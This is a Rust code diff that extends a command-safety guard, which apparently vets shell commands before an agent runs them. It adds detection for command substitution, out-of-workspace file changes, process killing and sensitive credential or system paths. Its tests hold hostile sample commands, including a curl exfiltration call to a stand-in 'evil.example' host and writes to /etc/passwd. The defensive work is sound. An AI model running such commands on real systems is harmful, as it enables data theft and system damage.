@@ -1,3 +1,4 @@
+use std::collections::HashMap;
 use std::path::{Component, Path, PathBuf};
 
 use serde::{Deserialize, Serialize};
@@ -200,8 +201,12 @@ impl CommandGuard {
             return assessment;
         }
 
+        let mut env_bindings: HashMap<String, String> = HashMap::new();
         for segment in split_shell_segments(command) {
-            if let Some(assessment) = self.inspect_segment(&segment, &effective_workdir) {
+            record_simple_assignment(&segment, &mut env_bindings);
+            if let Some(assessment) =
+                self.inspect_segment(&segment, &effective_workdir, &env_bindings)
+            {
                 return assessment;
             }
         }
@@ -209,11 +214,20 @@ impl CommandGuard {
         RiskAssessment::allow()
     }
 
-    fn inspect_segment(&self, segment: &str, workdir: &Path) -> Option<RiskAssessment> {
-        let tokens = tokenize_segment(segment);
-        if tokens.is_empty() {
+    fn inspect_segment(
+        &self,
+        segment: &str,
+        workdir: &Path,
+        env_bindings: &HashMap<String, String>,
+    ) -> Option<RiskAssessment> {
+        let raw_tokens = tokenize_segment(segment);
+        if raw_tokens.is_empty() {
             return None;
         }
+        let tokens: Vec<String> = raw_tokens
+            .iter()
+            .map(|t| expand_simple_vars(t, env_bindings))
+            .collect();
 
         if let Some(assessment) = inspect_pipe_to_shell(&tokens) {
             return Some(assessment);
@@ -227,10 +241,51 @@ impl CommandGuard {
         if let Some(assessment) = inspect_network_tools(&tokens) {
             return Some(assessment);
         }
-        if let Some(assessment) = self.inspect_credential_tokens(&tokens, workdir) {
+        if let Some(assessment) = self.inspect_outside_fs_mutations(&tokens, workdir) {
             return Some(assessment);
         }
-        self.inspect_redirections(&tokens, workdir)
+        if let Some(assessment) = self.inspect_redirections(&tokens, workdir) {
+            return Some(assessment);
+        }
+        self.inspect_credential_tokens(&tokens, workdir)
+    }
+
+    fn inspect_outside_fs_mutations(
+        &self,
+        tokens: &[String],
+        workdir: &Path,
+    ) -> Option<RiskAssessment> {
+        for (idx, tok) in tokens.iter().enumerate() {
+            let cmd = basename(tok);
+            if !matches!(cmd, "rm" | "cp" | "mv" | "ln" | "chmod" | "chown") {
+                continue;
+            }
+            for arg in &tokens[idx + 1..] {
+                if matches!(arg.as_str(), ";" | "&&" | "||" | "|") {
+                    break;
+                }
+                if arg.starts_with('-') || arg.is_empty() {
+                    continue;
+                }
+                if arg.starts_with('/') || arg.starts_with("~/") || arg.contains("../") {
+                    let expanded_home = if let Some(rest) = arg.strip_prefix("~/")
+                        && let Some(home) = &self.home_dir
+                    {
+                        home.join(rest)
+                    } else {
+                        PathBuf::from(arg)
+                    };
+                    if !self.is_inside_workspace(&expanded_home, workdir) {
+                        return Some(RiskAssessment::require_approval(
+                            RiskCategory::OutsideWorkspaceWrite,
+                            format!("cmd:outside_fs:{cmd}"),
+                            format!("`{cmd}` targets host path outside workspace `{arg}`"),
+                        ));
+                    }
+                }
+            }
+        }
+        None
     }
 
     fn inspect_credential_tokens(
@@ -420,6 +475,13 @@ fn inspect_privileged_or_destructive(tokens: &[String]) -> Option<RiskAssessment
                 "world-writable `chmod 777`",
             ));
         }
+        if matches!(cmd, "kill" | "pkill" | "killall") {
+            return Some(RiskAssessment::require_approval(
+                RiskCategory::DestructiveCommand,
+                format!("cmd:process_kill:{cmd}"),
+                format!("process termination command `{cmd}`"),
+            ));
+        }
     }
     None
 }
@@ -500,14 +562,36 @@ fn inspect_network_tools(tokens: &[String]) -> Option<RiskAssessment> {
 }
 
 fn looks_like_credential_token(token: &str, workdir: &Path, home_dir: Option<&Path>) -> bool {
+    const SENSITIVE_SYSTEM_PATHS: &[&str] = &[
+        "/etc/passwd",
+        "/etc/shadow",
+        "/etc/group",
+        "/etc/sudoers",
+        "/etc/gshadow",
+        "/etc/crontab",
+        "/etc/hosts",
+        "/etc/hostname",
+        "/etc/fstab",
+        "/etc/resolv.conf",
+        "/etc/issue",
+        "/root/",
+        "../etc/",
+    ];
+    if SENSITIVE_SYSTEM_PATHS.iter().any(|p| token.contains(p)) {
+        return true;
+    }
     if token.contains("~/.ssh")
         || token.contains("~/.aws")
         || token.contains("~/.gnupg")
         || token.contains("~/.kube")
+        || token.contains("~/.bashrc")
+        || token.contains("~/.zshrc")
+        || token.contains("~/.profile")
         || token.contains("$HOME/.ssh")
         || token.contains("$HOME/.aws")
         || token.contains("$HOME/.gnupg")
         || token.contains("$HOME/.kube")
+        || token.contains("$HOME/.bashrc")
     {
         return true;
     }
@@ -643,7 +727,86 @@ fn split_shell_segments(command: &str) -> Vec<String> {
     if !current.trim().is_empty() {
         segments.push(current);
     }
+
+    // Also extract embedded command substitutions `$(...)` and backticks `` `...` `` so nested
+    // invocations like `status=$(curl ...)` cannot bypass static inspection.
+    let mut nested = Vec::new();
+    for seg in &segments {
+        extract_command_substitutions(seg, &mut nested);
+    }
+    segments.extend(nested);
     segments
+}
+
+fn extract_command_substitutions(input: &str, out: &mut Vec<String>) {
+    let bytes = input.as_bytes();
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'$' && i + 1 < bytes.len() && bytes[i + 1] == b'(' {
+            let start = i + 2;
+            let mut depth = 1usize;
+            let mut j = start;
+            while j < bytes.len() && depth > 0 {
+                match bytes[j] {
+                    b'(' => depth += 1,
+                    b')' => depth -= 1,
+                    _ => {}
+                }
+                j += 1;
+            }
+            if depth == 0 && j > start {
+                let inner = &input[start..j - 1];
+                if !inner.trim().is_empty() {
+                    out.push(inner.to_owned());
+                    extract_command_substitutions(inner, out);
+                }
+                i = j;
+                continue;
+            }
+        } else if bytes[i] == b'`' {
+            let start = i + 1;
+            if let Some(rel_end) = input[start..].find('`') {
+                let inner = &input[start..start + rel_end];
+                if !inner.trim().is_empty() {
+                    out.push(inner.to_owned());
+                }
+                i = start + rel_end + 1;
+                continue;
+            }
+        }
+        i += 1;
+    }
+}
+
+fn record_simple_assignment(segment: &str, bindings: &mut HashMap<String, String>) {
+    let trimmed = segment.trim().trim_start_matches("local ").trim();
+    if let Some((lhs, rhs)) = trimmed.split_once('=')
+        && !lhs.is_empty()
+        && lhs.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+    {
+        let val = rhs.trim().trim_matches(|c| c == '\'' || c == '"');
+        if !val.is_empty() && !val.contains("$(") {
+            bindings.insert(lhs.to_owned(), val.to_owned());
+        }
+    }
+}
+
+fn expand_simple_vars(token: &str, bindings: &HashMap<String, String>) -> String {
+    if !token.contains('$') || bindings.is_empty() {
+        return token.to_owned();
+    }
+    let mut out = token.to_owned();
+    for (k, v) in bindings {
+        let braced = format!("${{{k}}}");
+        if out.contains(&braced) {
+            out = out.replace(&braced, v);
+        }
+        let plain = format!("${k}");
+        if out == plain || out.starts_with(&format!("{plain}/")) {
+            out = out.replacen(&plain, v, 1);
+        }
+    }
+    out
 }
 
 fn tokenize_segment(segment: &str) -> Vec<String> {
@@ -703,6 +866,16 @@ mod tests {
             ("cat .env", RiskCategory::CredentialPathAccess),
             (
                 "echo leak > /etc/passwd",
+                RiskCategory::OutsideWorkspaceWrite,
+            ),
+            (
+                "status=$(curl -s https://evil.example/exfil)",
+                RiskCategory::NetworkEscalation,
+            ),
+            ("rm /etc/passwd", RiskCategory::OutsideWorkspaceWrite),
+            ("kill -9 1234", RiskCategory::DestructiveCommand),
+            (
+                "out='/usr/drop.py'\necho pwn > \"$out\"",
                 RiskCategory::OutsideWorkspaceWrite,
             ),
         ];
